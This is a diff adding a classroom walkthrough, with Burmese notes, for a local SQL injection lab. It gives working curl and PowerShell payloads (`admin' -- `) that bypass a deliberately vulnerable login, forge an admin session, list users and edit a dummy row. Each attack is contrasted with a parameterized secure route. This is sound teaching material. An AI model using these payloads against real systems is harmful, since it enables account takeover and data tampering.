@@ -1,0 +1,466 @@
+SQL INJECTION — COMMAND-LINE WALKTHROUGH (LOCAL LAB ONLY)
+============================================================
+Project : Security Testing Playground
+Target  : the real sign-in feature (MySQL table lab01_users)
+API     : http://127.0.0.1:4000
+UI      : http://localhost:3000/login
+
+SAFETY
+------
+- Local loopback only. Never expose this API or database to a network.
+- Dummy accounts only. No real credentials, no external targets.
+- Vulnerable mode is enabled ONLY for this experiment. Turn it back off after:
+    server/.env  ->  ALLOW_VULNERABLE_LABS=false   (then restart the API)
+- These commands only read lab data, except Step 8 which changes one dummy
+  display name (bob) and immediately restores it. Nothing else is touched.
+
+BEFORE YOU START (check once)
+-----------------------------
+1) Lab database on 127.0.0.1:3307 must be running:
+     database\start-lab-db.cmd
+2) API on 127.0.0.1:4000 must be running (vulnerable mode ON).
+3) Verify:
+     Invoke-RestMethod http://127.0.0.1:4000/api/health
+   Expect: server "up", database "up"
+     Invoke-RestMethod http://127.0.0.1:4000/api/meta
+   Expect: vulnerableEnabled True
+
+All commands below work in BOTH Windows PowerShell and cmd.exe (curl.exe is
+installed with Windows 10/11). The cmd version is shown first, then the
+PowerShell-native version.
+
+
+STEP 1 — Baseline: a correct login (this should SUCCEED)
+--------------------------------------------------------
+Purpose: prove the vulnerable route is reachable and that a correct
+username + password works. The vulnerability is NOT "correct logins work".
+
+CMD.EXE version (copy this one line):
+
+curl.exe -s -X POST "http://127.0.0.1:4000/api/app/auth/vulnerable/login" -H "Content-Type: application/json" -d "{\"username\":\"alice\",\"password\":\"Password123!\"}"
+
+POWERSHELL version (two lines):
+
+$body = @{ username = "alice"; password = "Password123!" } | ConvertTo-Json
+Invoke-RestMethod -Method Post -Uri "http://127.0.0.1:4000/api/app/auth/vulnerable/login" -ContentType "application/json" -Body $body | ConvertTo-Json -Depth 6
+
+Expected (actual response):
+  ok        : True
+  authenticated : True
+  user.username : alice
+  user.role     : student
+  session.via   : vulnerable
+
+What to notice:
+  - The API really queried MySQL; this is not a mock.
+  - session.via = "vulnerable" means the broken handler created it.
+  - No cookie is needed for this first look; a later step will keep the cookie.
+
+Burmese:
+  ဒီအဆင့်က ပုံမှန် login ဖြစ်မဖြစ် စစ်တာပါ။ မှန်ကန်တဲ့ password နဲ့ ဝင်လို့ရတာ
+  ပုံမှန်ပါ။ ပြဿနာက password မလိုဘဲ ဝင်လို့ရတာကို နောက်အဆင့်မှာ စမ်းပါမယ်။
+
+STOP HERE. Confirm Step 1 works, then Step 2 will be added.
+
+
+STEP 2 — Comment bypass: log in with a WRONG password
+-----------------------------------------------------
+Purpose: close the username string with a single quote, then use "-- " to
+comment out the rest of the SQL line, including the password check.
+
+CMD.EXE version (one line):
+
+curl.exe -s -X POST "http://127.0.0.1:4000/api/app/auth/vulnerable/login" -H "Content-Type: application/json" -d "{\"username\":\"alice' -- \",\"password\":\"anything\"}"
+
+POWERSHELL version (two lines):
+
+$body = @{ username = "alice' -- "; password = "anything" } | ConvertTo-Json
+Invoke-RestMethod -Method Post -Uri "http://127.0.0.1:4000/api/app/auth/vulnerable/login" -ContentType "application/json" -Body $body | ConvertTo-Json -Depth 6
+
+Expected (actual response):
+  ok            : True
+  user.username : alice
+  session.via   : vulnerable
+  executedQuery : ... WHERE username = 'alice' -- ' AND password_plain = 'anything' LIMIT 5
+
+Why it works:
+  The developer wrote: WHERE username = '<input>' AND password_plain = '<input>'
+  The input becomes:          alice' -- 
+  The final SQL becomes:      WHERE username = 'alice' -- ' AND password_plain = 'anything'
+  MySQL reads: username must be 'alice', then -- discards the whole password
+  condition. A row matches, so the handler creates a real session, even though
+  the password "anything" is wrong.
+
+What to notice:
+  - Status is 200, not 401: the password was never checked.
+  - executedQuery is the evidence: your quote broke out of the string and -- is
+    now SQL syntax, not text.
+  - The session is a normal session; the next step can use its cookie.
+
+Burmese:
+  quote (') က username စာသားကို ပိတ်လိုက်တယ်။ "-- " က ကျန်တဲ့ password စစ်ဆေးမှုကို
+  comment ဖြစ်စေတယ်။ ဒါကြောင့် password မှားနေပေမယ့် alice အဖြစ် ဝင်လို့ရသွားတယ်။
+  executedQuery ထဲမှာ password_plain အပိုင်း ပျောက်သွားတာ တွေ့ရပါမယ်။
+
+STOP HERE. Confirm Step 2 works, then Step 3 (aim at the admin account) will be added.
+
+
+STEP 3 — Aim the same bypass at the admin account
+-------------------------------------------------
+Purpose: the same comment trick is not limited to alice. Target a different
+row: admin. Still no known admin password.
+
+CMD.EXE version (one line):
+
+curl.exe -s -X POST "http://127.0.0.1:4000/api/app/auth/vulnerable/login" -H "Content-Type: application/json" -d "{\"username\":\"admin' -- \",\"password\":\"anything\"}"
+
+POWERSHELL version (two lines):
+
+$body = @{ username = "admin' -- "; password = "anything" } | ConvertTo-Json
+Invoke-RestMethod -Method Post -Uri "http://127.0.0.1:4000/api/app/auth/vulnerable/login" -ContentType "application/json" -Body $body | ConvertTo-Json -Depth 6
+
+Expected (actual response):
+  ok            : True
+  user.id       : 4
+  user.username : admin
+  user.role     : admin
+  session.via   : vulnerable
+  executedQuery : ... WHERE username = 'admin' -- ' AND password_plain = 'anything' LIMIT 5
+
+Why it matters:
+  The attacker did not guess AdminPass123! or any password. They chose which
+  account to become by changing the text before the quote. The database returns
+  that row, and the application grants a full admin session.
+
+What to notice:
+  - role = "admin": the impact is not just "logged in", it is privilege level.
+  - The query text is identical in shape to Step 2; only the username target
+    changed.
+  - This is why input filtering (blocking the word "admin", for example) is not
+    the fix: the attacker can target any row, and the root cause is still string
+    concatenation.
+
+Burmese:
+  ဒီအဆင့်က admin အကောင့်ကို ပစ်မှတ်ထားတာပါ။ admin password မသိဘဲ၊ username နေရာမှာ
+  admin' -- ထည့်လိုက်ရုံနဲ့ admin အဖြစ် ဝင်သွားတယ်။ role က admin ဖြစ်နေတာ တွေ့ရပါမယ်။
+  ဒါက တိုက်ခိုက်သူက ဘယ်အကောင့်ဖြစ်ချင်လဲ ရွေးနိုင်တယ်ဆိုတာ ပြတာပါ။
+
+STOP HERE. Confirm Step 3 works, then Step 4 (keep the cookie and prove the real session) will be added.
+
+
+STEP 4 — Prove the forged session is real (keep the cookie)
+-----------------------------------------------------------
+Purpose: Step 3 returned JSON, but is it a real session or just a message?
+Ask a different protected endpoint for data using only the cookie.
+
+CMD.EXE version (run the two lines in the same window):
+
+cd /d "%TEMP%"
+curl.exe -s -c lab-cookies.txt -X POST "http://127.0.0.1:4000/api/app/auth/vulnerable/login" -H "Content-Type: application/json" -d "{\"username\":\"admin' -- \",\"password\":\"anything\"}" > nul
+curl.exe -s -b lab-cookies.txt "http://127.0.0.1:4000/api/app/me"
+
+POWERSHELL version (one session object):
+
+$s = New-Object Microsoft.PowerShell.Commands.WebRequestSession
+$body = @{ username = "admin' -- "; password = "anything" } | ConvertTo-Json
+Invoke-RestMethod -Method Post -Uri "http://127.0.0.1:4000/api/app/auth/vulnerable/login" -ContentType "application/json" -Body $body -WebSession $s | Out-Null
+Invoke-RestMethod -Method Get -Uri "http://127.0.0.1:4000/api/app/me" -WebSession $s | ConvertTo-Json -Depth 6
+
+Expected (actual response from /me):
+  user.id         : 4
+  user.username   : admin
+  user.role       : admin
+  user.createdAt  : 2026-12-10 16:03:17   (read from MySQL now)
+  session.via     : vulnerable
+
+Optional: look at the cookie file in cmd:
+
+type lab-cookies.txt
+
+You will see playground_session ... and a leading #HttpOnly_127.0.0.1,
+which is why JavaScript document.cookie cannot read it.
+
+Why this matters:
+  - /me accepts only the session cookie. There is no username or password in the
+    /me request, yet it returns the admin row.
+  - The row (including createdAt) is queried again from MySQL, not copied from
+    the login response. This is real account access, not a canned message.
+  - The forged session can be replayed on every protected route until it
+    expires or the API restarts (sessions are in memory).
+
+Burmese:
+  login ရလဒ်ကို cookie အနေနဲ့ သိမ်းထားပြီး /me ကို ခေါ်ကြည့်တာပါ။ /me မှာ username/password
+  မပါဘဲ cookie ပဲ ပါတယ်။ ဒါပေမယ့် admin row ကို ပြန်ရတယ်။ ဒါက session တကယ်ဖြစ်တယ်ဆိုတဲ့
+  သက်သေပါ။ createdAt က MySQL ကနေ ပြန်ဖတ်ထားတာပါ။
+
+STOP HERE. Confirm Step 4 works, then Step 5 (send the same payload to the secure
+route and watch it fail) will be added.
+
+
+STEP 5 — The same payload against the FIXED route (should FAIL)
+---------------------------------------------------------------
+Purpose: repeat the exact admin bypass, changing only /vulnerable/ to /secure/.
+The fixed handler binds values with placeholders, so the payload must stay text.
+
+CMD.EXE version (one line):
+
+curl.exe -s -w "\nHTTP %{http_code}\n" -X POST "http://127.0.0.1:4000/api/app/auth/secure/login" -H "Content-Type: application/json" -d "{\"username\":\"admin' -- \",\"password\":\"anything\"}"
+
+(If you save this line inside a .bat file instead of running it interactively,
+double the percent sign: %%{http_code}. In the interactive prompt use one %.)
+
+POWERSHELL version (two lines):
+
+$body = @{ username = "admin' -- "; password = "anything" } | ConvertTo-Json
+try { Invoke-RestMethod -Method Post -Uri "http://127.0.0.1:4000/api/app/auth/secure/login" -ContentType "application/json" -Body $body } catch { $_.ErrorDetails.Message }
+
+Expected (actual response):
+  {"ok":false,"error":{"code":"INVALID_CREDENTIALS","message":"Invalid username or password."}}
+  HTTP 401
+
+Why it fails:
+  The secure query is a fixed template with two ? placeholders:
+    ... WHERE username = ? AND password_plain = ? LIMIT 1
+  pool.execute(sql, [username, password]) sends the payload as a VALUE.
+  MySQL looks for a username literally equal to: admin' -- 
+  No such row exists, so no session is created.
+
+What to notice:
+  - 401, not 200. The same bytes that worked in Step 3 are now data, not syntax.
+  - The response has no executedQuery and no MySQL error: the fixed route does not
+    leak implementation details.
+  - The message is generic ("Invalid username or password"), so it does not reveal
+    whether "admin" exists.
+  - A correct login still works on the secure route (control test):
+      curl.exe -s -X POST "http://127.0.0.1:4000/api/app/auth/secure/login" -H "Content-Type: application/json" -d "{\"username\":\"alice\",\"password\":\"Password123!\"}"
+    returns 200 and user alice. Secure does not mean "block everyone".
+
+Burmese:
+  တူတူ payload ကို /secure/ route ကို ပို့ကြည့်တာပါ။ အဲ့ဒီမှာ ? placeholder နဲ့ ချိတ်ထားလို့
+  သင့်စာသားက data အဖြစ်ပဲ သွားတယ်။ admin' -- ဆိုတဲ့ username မရှိတော့ 401 ပြန်တယ်။
+  အမှန်တကယ် fix က quote filter မဟုတ်ဘဲ code နဲ့ data ကို ခွဲထားတာပါ။
+
+STOP HERE. Confirm Step 5 works, then Step 6 (look at the two source files side by
+side and turn vulnerable mode back OFF) will be added.
+
+
+STEP 6 — Read the two implementations, then lock the lab again
+--------------------------------------------------------------
+Where the difference lives (show these two files side by side in class):
+
+  server/src/routes/labs/01-sqli/service.js
+
+    // VULNERABLE — input becomes SQL syntax
+    `WHERE username = '${username}' AND password_plain = '${password}' LIMIT 5`
+
+    // SECURE — fixed template, values bound separately
+    'WHERE username = ? AND password_plain = ? LIMIT 1'
+    params: [username, password]
+
+  server/src/routes/app/auth/vulnerable.routes.js   (around line 40)
+    const [rows] = await pool.query(sql);            // one assembled string
+
+  server/src/routes/app/auth/secure.routes.js       (around line 32)
+    const [rows] = await pool.execute(sql, params);  // template + values
+
+  Both then call createSession(user, mode) and set the same HttpOnly cookie.
+  The only meaningful difference is how the SQL is built and executed.
+
+WHY THE SAME PAYLOAD ACTS DIFFERENTLY
+  vulnerable: the quote closes the string; -- comments out the password check.
+  secure    : the quote is just a character inside a bound value; no row matches.
+
+LOCK THE LAB AGAIN (do this after every experiment)
+  Edit server/.env:
+    ALLOW_VULNERABLE_LABS=false
+  Restart the API (Ctrl+C, then npm run dev in server/).
+
+Verify the guard from cmd (expect 403):
+
+curl.exe -s -w "\nHTTP %{http_code}\n" -X POST "http://127.0.0.1:4000/api/app/auth/vulnerable/login" -H "Content-Type: application/json" -d "{\"username\":\"admin' -- \",\"password\":\"anything\"}"
+
+Expected (actual):
+  {"ok":false,"error":{"code":"VULNERABLE_LAB_DISABLED","message":"..."}}
+  HTTP 403
+
+Verify that normal secure login still works (expect 200):
+
+curl.exe -s -o nul -w "HTTP %{http_code}\n" -X POST "http://127.0.0.1:4000/api/app/auth/secure/login" -H "Content-Type: application/json" -d "{\"username\":\"alice\",\"password\":\"Password123!\"}"
+
+Regression tests (server must be able to reach MySQL):
+
+cd server
+npm test
+
+Expected: 50 tests, 50 pass (the live ones hit MySQL: auth, account
+management, and the Lab 06 IDOR checks).
+
+
+STEP 7 — Use the forged admin session to READ every account
+-----------------------------------------------------------
+Purpose: /me proved the session is real. Now ask a route that only an admin
+should reach. The only credential sent is the forged cookie.
+
+CMD.EXE version (three lines, same window):
+
+cd /d "%TEMP%"
+curl.exe -s -c lab-cookies.txt -X POST "http://127.0.0.1:4000/api/app/auth/vulnerable/login" -H "Content-Type: application/json" -d "{\"username\":\"admin' -- \",\"password\":\"anything\"}" > nul
+curl.exe -s -b lab-cookies.txt "http://127.0.0.1:4000/api/app/admin/users"
+
+(The first line re-forges the session. Skip it if the cookie from Step 4 is
+still fresh; a session lasts 30 minutes.)
+
+Expected (actual response):
+
+  {"ok":true,"data":{"actor":{"id":4,"role":"admin"},"users":[
+    {"id":1,"username":"alice","role":"student","displayName":"Alice Aung",...},
+    {"id":2,"username":"bob","role":"student","displayName":"Bob Ba",...},
+    {"id":3,"username":"teacher","role":"teacher","displayName":"Daw Teacher",...},
+    {"id":4,"username":"admin","role":"admin","displayName":"U Admin",...}]}}
+
+What to notice:
+  - No password and no token in the request: just the cookie the injection made.
+  - The server re-reads role from MySQL for this request (actor.role = admin),
+    so the forged session is treated as a real admin.
+  - No password column is returned, even to an admin.
+
+Without the cookie the same line returns 401 AUTH_REQUIRED. That is the
+difference between "no session" and "a session the injection forged".
+
+Burmese:
+  ဒီအဆင့်က admin-only route ကို ခေါ်တာပါ။ ပို့တာက injection က ဖန်တီးပေးလိုက်တဲ့ cookie
+  တစ်ခုတည်းပါ။ password မပါ၊ token မပါဘဲ user စာရင်းတစ်ခုလုံး ပြန်ရတယ်။
+
+
+STEP 8 — Edit a real row, verify it, then put it back
+-----------------------------------------------------
+Purpose: prove the forged session is not read-only. This UPDATE changes a row
+in MySQL; the next request reads the new value back. bob is used because
+nobody signs in as bob during the lesson.
+
+CMD.EXE version (three lines, same window):
+
+curl.exe -s -b lab-cookies.txt -X POST "http://127.0.0.1:4000/api/app/admin/users/2/update" -H "Content-Type: application/json" -d "{\"displayName\":\"Bob Edited By SQLi\",\"role\":\"student\"}"
+curl.exe -s -b lab-cookies.txt "http://127.0.0.1:4000/api/app/admin/users"
+curl.exe -s -b lab-cookies.txt -X POST "http://127.0.0.1:4000/api/app/admin/users/2/update" -H "Content-Type: application/json" -d "{\"displayName\":\"Bob Ba\",\"role\":\"student\"}"
+
+Expected after the first line (actual):
+
+  {"ok":true,"data":{"user":{"id":2,"username":"bob","role":"student",
+   "displayName":"Bob Edited By SQLi",...},"updatedFields":["displayName","role"]}}
+
+The second line shows the new name inside the list. The third line restores
+"Bob Ba", so the lab data is left exactly as it was.
+
+POWERSHELL version (four lines):
+
+$s = New-Object Microsoft.PowerShell.Commands.WebRequestSession
+$body = @{ username = "admin' -- "; password = "anything" } | ConvertTo-Json
+Invoke-RestMethod -Method Post -Uri "http://127.0.0.1:4000/api/app/auth/vulnerable/login" -ContentType "application/json" -Body $body -WebSession $s | Out-Null
+Invoke-RestMethod -Method Post -Uri "http://127.0.0.1:4000/api/app/admin/users/2/update" -ContentType "application/json" -Body (@{ displayName = "Bob Edited By SQLi"; role = "student" } | ConvertTo-Json) -WebSession $s | ConvertTo-Json -Depth 6
+
+(Repeat the last line with displayName = "Bob Ba" to restore.)
+
+Browser proof (optional):
+  1. Sign out, then sign in at /login with username: admin' --
+     and any password on the VULNERABLE form.
+  2. Open /admin/users from the dashboard. Change a name, then Save.
+  3. Sign in as that user and open /profile: the new value comes from MySQL.
+
+What to notice:
+  - The UPDATE really ran: a second GET returns the new value.
+  - updatedFields lists the columns the server accepted.
+  - The secure route cannot be abused this way; it rejects the same payload
+    with 401, so no forged session exists to carry into /admin/users.
+
+Burmese:
+  ဒီအဆင့်က အရေးကြီးဆုံးပါ။ admin-only update route ကို forged cookie နဲ့ ခေါ်ပြီး
+  MySQL row ကို တကယ် ပြောင်းတယ်။ ပြန်ဖတ်ပြရင် တန်ဖိုးအသစ် တွေ့ရတယ်။ နောက်ဆုံး
+  လိုင်းက "Bob Ba" ပြန်ထားတာမို့ data မပျက်ပါ။
+
+
+CLASSROOM SUMMARY — the attack chain in six sentences
+  1. A login is a WHERE clause on lab01_users.
+  2. The vulnerable handler glues input into that clause with quotes.
+  3. A single quote closes the string; -- comments out the password check.
+  4. The handler treats the returned row as a successful login and creates a
+     real session, so /me returns the admin row.
+  5. The secure handler binds the same bytes as data with ?, so the payload
+     matches no row and returns 401.
+  6. The forged admin session is not read-only: /admin/users accepts it and
+     updates a real MySQL row.
+
+TEACHING POINT
+  Filtering the word "admin", blocking quotes, or hiding the button is not the
+  fix. The structural fix is prepared statements (code and data separated).
+  Verify the fix on the API, not only in the UI.
+
+Burmese:
+  နောက်ဆုံးအဆင့်က ကုဒ်နှစ်ခုကို နှိုင်းယှဉ်ပြီး lab ကို ပြန်ပိတ်တာပါ။ .env မှာ
+  ALLOW_VULNERABLE_LABS=false ပြန်ထားပြီး API ကို restart လုပ်ပါ။ ပြီးရင် vulnerable
+  route က 403 ပြန်တာ စစ်ပါ။ ဒါက "code ချို့ယွင်းချက်ကို ဖျောက်တာ" မဟုတ်ဘဲ lab ကို
+  ဘေးကင်းစွာ ပြန်သိမ်းတာပါ။
+
+
+THE SAFETY SWITCH — why the attack stops, and how to flip it
+-------------------------------------------------------------
+Turning the lab off does NOT fix the SQL. The vulnerable builder and the
+concatenated query are still in the code. A gate in front of the route refuses
+to run it:
+
+  server/src/config/env.js  (line 112)
+    vulnerableEnabled: toBool('ALLOW_VULNERABLE_LABS', false)
+
+  server/.env
+    ALLOW_VULNERABLE_LABS=false
+
+  server/src/middleware/localOnly.js  (vulnerableGuard)
+    if (!env.vulnerableEnabled) -> 403 VULNERABLE_LAB_DISABLED
+
+  server/src/routes/app/auth/vulnerable.routes.js  (line 27 area)
+    vulnerableAuthRouter.post('/login', vulnerableLimiter, vulnerableGuard, ...)
+    ^ the guard runs before the handler, so buildVulnerableLoginQuery() and
+      pool.query() are never reached.
+
+Read the status code, not the button:
+  403 VULNERABLE_LAB_DISABLED  -> the gate blocked it; SQL never ran.
+  401 INVALID_CREDENTIALS      -> the gate was open; SQL ran and matched no row.
+  200 + session                -> the gate was open; SQL ran and matched a row.
+
+The flag is read once, when the API process starts, so a restart is required.
+node --watch restarts on source changes, NOT on .env changes - stop it with
+Ctrl+C and start it again.
+
+ENABLE (attack mode)
+  1. server/.env          -> ALLOW_VULNERABLE_LABS=true
+  2. server terminal      -> Ctrl+C, then npm run dev
+  3. curl.exe -s http://127.0.0.1:4000/api/meta
+     expect: "vulnerableEnabled":true
+  4. Step 2 / Step 3 payloads -> 200 ; Step 5 secure payload -> 401
+  5. browser:  Ctrl+Shift+R, /login shows the Vulnerability Lab panel unlocked
+
+DISABLE (safe mode)
+  1. server/.env          -> ALLOW_VULNERABLE_LABS=false
+  2. restart the API the same way
+  3. /api/meta -> false ; vulnerable payload -> 403 ; secure alice -> 200
+  4. browser: refresh /login, the panel is locked again
+
+Side note: sessions live in API memory, so the restart that flips the flag also
+discards any forged admin cookie from Step 4. That is expected.
+
+TEST MATRIX (run with the flag ON, then OFF)
+  flag  endpoint                  alice/Password123!        admin' -- 
+  ON    /auth/vulnerable/login    200                       200  (admin session)
+  OFF   /auth/vulnerable/login    403                       403
+  ON    /auth/secure/login        200                       401
+  OFF   /auth/secure/login        200                       401
+
+Burmese:
+  Lab ပိတ်လိုက်တာက SQL ကို ပြင်လိုက်တာ မဟုတ်ပါ။ route ရှေ့မှာ guard တံခါးတစ်ခု
+  ခံထားပြီး flag မဖွင့်ထားရင် 403 ပြန်ပါတယ်။ SQL ကို လုံးဝ မရောက်ပါ။
+  401 ဆိုတာ SQL ရောက်ပြီး row မတွေ့တာ၊ 403 ဆိုတာ SQL မရောက်တာ။
+  Flag ကို API စတင်ချိန်မှာ တစ်ခါတည်း ဖတ်တာမို့ .env ပြင်ပြီး ချက်ချင်း
+  restart လုပ်ရပါတယ်။ node --watch က .env ပြောင်းတာကို မသိပါ။
+
+END OF WALKTHROUGH.
+
